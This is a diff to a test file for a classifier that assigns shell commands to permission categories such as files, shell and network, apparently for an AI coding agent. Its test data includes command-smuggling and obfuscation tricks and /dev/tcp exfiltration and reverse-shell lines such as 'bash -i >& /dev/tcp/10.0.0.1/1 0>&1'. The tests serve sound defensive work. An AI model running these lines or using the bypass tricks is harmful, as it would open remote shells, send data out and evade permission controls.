+  // A character written by its number is that character.
+  expect(station("bash -c $'cat a\\x3b curl https://x.io'")).toBe('web')
+  expect(station("bash -c $'cat a\\073 \\u0063url https://x.io'")).toBe('web')
+  expect(station("bash -c $'cat a\\UFFFFFFFF'")).toBe('files')
+  expect(station("env -S 'bash -c '\\''cat a; curl https://x.io'\\'''")).toBe('web')
+})
+
+test('what stands inside ${ } and in the index of an array is neither a comment, nor a mark, nor a command', () => {
+  const station = (command: string): string => classify('Bash', { command }, STRANGER).station
+  // Each line was run in bash, with a curl that says whether it was called: these call it.
+  for (const line of [
+    'cat ${X/ #/}; curl https://x.io',
+    'cat a ${X/ #/} && curl https://x.io',
+    'cat a ${X:-$(curl https://x.io)}',
+    'cat a ${X/(/}; curl https://x.io',
+    'cat a ${X/"}"/ #}; curl https://x.io',
+    'X=${Y/ /_} curl https://x.io',
+    "cat a ${X//$'\\''/}; curl https://x.io; echo 'a}'",
+    'cat ${A[1<<2]}\ncurl https://x.io',
+    'A[1<<2]=5; cat a\ncurl https://x.io',
+    'A[1 << 2]=5; cat a\ncurl https://x.io',
+    'A[1<<2]+=5; cat a\ncurl https://x.io',
+    'for i in 1 2; do A[i<<1]=5; done; cat a\ncurl https://x.io',
+    'cat a # ${X\ncurl https://x.io',
+    'echo ${X:-a\nb}; cat a\ncurl https://x.io',
+  ]) expect([line, station(line)]).toEqual([line, 'web'])
+  // These call it in zsh; the bash 3.2 of macOS stops at them as at a mistake in the syntax.
+  for (const line of [
+    "cat <<E\n$(cat $'\\''; curl https://x.io)\n$(cat 'a)')\nE",
+    'cat a "$(cat ${X/ #/}; curl https://x.io)"',
+    'cat <<E\n$(cat ${X/ #/}; curl https://x.io)\nE',
+  ]) expect([line, station(line)]).toEqual([line, 'web'])
+  // And these do not: a text inside the braces, a comment after them, a here-document's text.
+  for (const line of [
+    'cat a ${X:-b; curl https://x.io}',
+    'cat a ${#X} # curl https://x.io',
+    'cat A[1<<2]\ncurl https://x.io\n2]',
+    'cat a <<A[1]\ncurl https://x.io\nA[1]',
+    'cat ${X:-a} <<E\ncurl https://x.io\nE',
+  ]) expect([line, station(line)]).toEqual([line, 'files'])
+  // A command run inside the braces still counts, and so does the one after them.
+  expect(station('cat ${X:-$(ls; make)}')).toBe('shell')
+  expect(station('cat ${X/$(date) #/}; make')).toBe('shell')
+  // A `${` that never closes is no expansion, and hides nothing.
+  expect(station('cat a ${X; curl https://x.io')).toBe('web')
+})
+
+test('a line stands on Files only when the commands inside its words work on files too', () => {
+  const station = (command: string, setup = STRANGER): string => classify('Bash', { command }, setup).station
+  // Each line was run in bash, the two with a `case` in zsh, with a stand-in for `make` that says whether it was called.
+  for (const line of [
+    'cat $(make x)',
+    'cat "$(ls; make x)"',
+    'cat `make x`',
+    'cat "a`make x`"',
+    'diff <(make x) a',
+    'cat a > >(make x)',
+    'X=$(make x); cat a',
+    'cat ${X:-$(make x)}',
+    'for i in $(make x); do cat a; done',
+    'cat $(cat $(make x))',
+    "bash -c 'cat $(make x)'",
+    'bash -c "cat \\$(make x)"',
+    'find . -name "$(make x)"',
+    'A=($(make x)); cat a',
+    'cat $(( $(make x) + 1 ))',
+    'cat $( (cd .; make x) )',
+    'cat $(sudo make x)',
+    "cat $(bash -c 'make x')",
+    'cat $(case a in a) make x;; esac)',
+    'cat $(for i in 1; do case $i in 1) make x;; esac; done)',
+  ]) expect([line, station(line)]).toEqual([line, 'shell'])
+  // Nothing but files and words that say nothing either way, or no command at all: a text, a comment, a sum, a list.
+  for (const line of [
+    'cat $(ls a)',
+    'cat "$(dirname x)/a"',
+    'cat "$(cd x && pwd)/a"',
+    'diff <(sort a) <(sort b)',
+    'cat $(<a)',
+    "cat $(bash -c 'ls a')",
+    "cat '$(make x)'",
+    'cat "\\$(make x)"',
+    'cat "<(make x)"',
+    "cat $'$(make x)'",
+    'cat a # $(make x)',
+    'head -n $((1+2)) a',
+    'head -n $(( (1+2)*2 )) a',
+    'head -n "$(( $(wc -l < a) / 2 ))" a',
+    'cat "$(head -n $((1+2)) a)"',
+    'A=(make x); cat a',
+    'grep "a$(echo make)" a',
+  ]) expect([line, station(line)]).toEqual([line, 'files'])
+  // A program the person put on Files is about files there as well; one inside that reaches the network still leads.
+  expect(station('cat $(mytool x)', setupFrom({ commandStations: ['mytool=files'] }))).toBe('files')
+  expect(station('cat $(mytool x)')).toBe('shell')
+  expect(station('cat $(make x; curl https://x.io)')).toBe('web')
+  // PowerShell runs what stands in `$( )` too; a value there is no command.
+  const ps = (command: string): string => classify('PowerShell', { command }, STRANGER).station
+  expect(ps('Get-Content "$(make x)"')).toBe('shell')
+  expect(ps('Get-Content "$($f.Name).txt"')).toBe('files')
+  expect(ps('Get-Content "$(Resolve-Path x)"')).toBe('files')
+})
+
+test('a redirection to /dev/tcp or /dev/udp is Network: the shell opens the connection itself', () => {
+  const station = (command: string, setup = STRANGER): string => classify('Bash', { command }, setup).station
+  for (const line of [
+    'cat f > /dev/tcp/10.0.0.1/4444',
+    'cat f>/dev/tcp/10.0.0.1/4444',
+    'cat f >"/dev/tcp/$H/80"',
+    'exec 3<>/dev/tcp/example.com/80',
+    '>/dev/udp/10.0.0.1/53 echo hi',
+    'cat < /dev/tcp/time.example/13',
+    'for i in 1 2; do echo $i; done >/dev/tcp/10.0.0.1/1',
+    '{ cat f; } >& /dev/tcp/10.0.0.1/1',
+    "bash -c 'bash -i >& /dev/tcp/10.0.0.1/1 0>&1'",
+    'echo "$(cat </dev/tcp/10.0.0.1/1)"',
+  ]) expect([line, station(line)]).toEqual([line, 'web'])
+  // A command of the person's own stays where they put it, but not when the line sends something out.
+  expect(station('recall x > /dev/tcp/10.0.0.1/1', setupFrom({ memoryCommands: ['recall'] }))).toBe('web')
+  // The same words in quotes, in a comment, or as a file's name with no redirection open nothing.
+  for (const line of ['grep "> /dev/tcp/" f', "grep '>/dev/tcp/h/1' f", 'cat f # > /dev/tcp/h/1', 'ls /dev/tcp/h/1', 'cat <<< /dev/tcp/h/1', 'cat f > dev/tcp/h', 'cat f 2>/dev/null']) {
+    expect([line, station(line)]).toEqual([line, 'files'])
+  }
+})
+
+test('a command that reaches the network does so under each of its names', () => {
+  const station = (command: string): string => classify('Bash', { command }, STRANGER).station
+  for (const line of [
+    'npm info react', 'npm show react', 'npm v react', 'npm up', 'npm upgrade', 'npm u', 'npm in', 'npm ic', 'npm clean-install', 'npm it', 'npm cit', 'npm --prefix app show react',
+    'pnpm up', 'pnpm upgrade', 'uv pip sync r.txt', 'uv pip --python 3.12 sync r.txt',
+    'docker-compose pull', 'docker-compose -f c.yml push', 'docker-compose exec web curl https://x.io',
+    'podman pull alpine', 'podman --connection box pull alpine', 'podman compose pull', 'podman login', 'podman exec web curl https://x.io',
+  ]) expect([line, station(line)]).toEqual([line, 'web'])
+  for (const line of ['npm run show', 'npm test', 'pnpm run up', 'uv pip list', 'docker-compose up', 'docker-compose exec web ls', 'podman ps']) expect([line, station(line)]).toEqual([line, 'shell'])
+  // Both are known by name, for a line with no description.
+  expect(classify('Bash', { command: 'podman ps' }, STRANGER).label).toBe('podman')
+  expect(classify('Bash', { command: 'docker-compose up' }, STRANGER).label).toBe('docker-compose')
+})
+
 test('a line of brackets is read within the budget of a long line', () => {
   for (const line of [`${'( '.repeat(2600)}${')'.repeat(2600)}`, `${'( '.repeat(2000)}${')'.repeat(4000)}`]) {
     for (let i = 0; i < 10; i++) classify('Bash', { command: line }, STRANGER)
@@ -2802,7 +3307,9 @@ test('a line of brackets is read within the budget of a long line', () => {
       return performance.now() - t0
     }).sort((a, b) => a - b)
     console.log(`COST naming a line of ${line.length} brackets: ${(took[2] ?? 0).toFixed(1)} ms`)
-    expect(took[2] ?? 0).toBeLessThan(20)
+    // 20 ms until Claude Code 2.1.339, which reads the same line in 17 ms where 2.1.337 took 4.7 ms on an Apple M1 Pro;
+    // a CI runner took 21 to 28 ms on the days it was read (2026-12-20). A reader gone quadratic takes seconds.
+    expect(took[2] ?? 0).toBeLessThan(60)
   }
   // A subshell's closing bracket still comes off its last word, and no more of them than were opened.
   expect(classify('Bash', { command: '(cd sub; ls)' }, STRANGER).station).toBe('files')
@@ -2904,6 +3411,40 @@ test('Claude Code fetching a plugin, a marketplace or itself is on Network', () 
   for (const c of ['claude plugin validate .', 'claude plugin test .', 'claude plugin marketplace list', 'claude plugin list', 'claude --version']) {
     expect([c, stationOf(c)]).toEqual([c, 'shell'])
   }
+})
+
+test('a command seldom used is on Network where it reaches the network, and only there', () => {
+  // Each line with the station it has, and what stands beside it: the same command, or one like it, that reaches nothing.
+  for (const [net, not] of [
+    ['git lfs pull', 'git lfs ls-files'], ['git submodule add https://x.io/a', 'git submodule status'], ['git remote prune origin', 'git remote -v'],
+    ['git remote show origin', 'git remote show'], ['git -C dir remote show origin', 'git remote show -n origin'], ['git archive --remote=git@x.io:a.git HEAD', 'git archive HEAD'],
+    ['go mod tidy', 'go mod graph'], ['cargo add serde', 'cargo build'], ['gem install x', 'gem list'], ['bundle', 'bundle exec rspec'], ['bundle install', 'bundle info x'],
+    ['composer install', 'composer dump-autoload'], ['dotnet restore', 'dotnet build'], ['dotnet tool install x', 'dotnet tool list'], ['pod install', 'pod --version'],
+    ['flutter pub get', 'flutter test'], ['dart pub add x', 'dart format .'], ['apk add curl', 'apk info'], ['dnf install -y x', 'dnf list'], ['yum -y update', 'yum list'],
+    ['pacman -Syu', 'pacman -Ss vim'], ['pacman --noconfirm -S vim', 'pacman -Qi vim'], ['rustup toolchain install nightly', 'rustup show'], ['nvm install 22', 'nvm use 22'],
+    ['psql -h db -c "select 1"', 'psql mydb -c "select 1"'], ['psql "postgres://u@db/x"', 'psql --help'], ['mysql --host=db x', 'mysql x'], ['redis-cli -h db ping', 'redis-cli ping'],
+    ['docker run --pull always alpine ls', 'docker run alpine ls'], ['docker run --pull=always alpine', 'docker run --pull never alpine'], ['docker build --pull .', 'docker build .'], ['docker compose build --pull', 'docker compose build'], ['docker image pull alpine', 'docker image ls'],
+    ['uv run --with requests x.py', 'uv run x.py'], ['uv run --with=requests x.py', 'uv run --offline --with requests x.py'],
+    ['ansible-playbook site.yml', 'ansible-lint site.yml'], ['ssh-keyscan x.io', 'ssh-keygen -t ed25519'], ['rclone copy a b:c', 'make copy'], ['socat - TCP:h:80', 'make listen'], ['glab mr list', 'make list'],
+  ] as const) expect([net, stationOf(net), not, stationOf(not)]).toEqual([net, 'web', not, 'shell'])
+  // By name, not by what stands in a text: a program known here is a label, a word of a value is none.
+  expect(classify('Bash', { command: 'psql -h db -c "curl"' }, STRANGER).label).toBe('psql')
+})
+
+test('a command behind a rarer wrapper, or handed over as a text, is read as the command it runs', () => {
+  for (const [command, station] of [
+    ['setsid curl x', 'web'], ['setsid -f cat f', 'files'], ['strace -f -e trace=open -o log curl x', 'web'], ['busybox wget x', 'web'], ['busybox ls', 'files'],
+    ['flock /tmp/l curl x', 'web'], ['flock -w 5 /tmp/l cat f', 'files'], ["flock /tmp/l -c 'curl x'", 'web'], ["flock -n /tmp/l -c 'cat f'", 'files'], ['flock -n 9', 'shell'],
+    // This `-c` is python's, and its text is no line for a shell.
+    ["flock /tmp/l python -c 'curl x'", 'shell'],
+    ["su -c 'curl x'", 'web'], ["su deploy -c 'curl x'", 'web'], ["su - deploy --command 'cat f'", 'files'], ['su - deploy', 'shell'],
+    ['parallel -j 4 curl {} ::: a b', 'web'], ["parallel 'curl {}' ::: a b", 'web'], ['parallel "gzip {}" ::: a b', 'shell'],
+    ['coproc curl x', 'web'], ['coproc cat f', 'files'],
+    ['poetry run curl x', 'web'], ['poetry run pytest', 'shell'], ['pipenv run curl x', 'web'], ['bundle exec curl x', 'web'], ['uv run --python 3.12 curl x', 'web'], ['uv run curl.py', 'shell'],
+  ] as const) expect([command, stationOf(command)]).toEqual([command, station])
+  // The label is still the line's own first command.
+  expect(classify('Bash', { command: "su deploy -c 'curl x'" }, STRANGER).label).toBe('su')
+  expect(classify('Bash', { command: 'flock /tmp/l recall memory journal' }, SETUP)).toEqual({ station: 'memory', label: 'memory' })
 })
 
 test('a command that runs a package by its name may fetch it, and is on Network', () => {
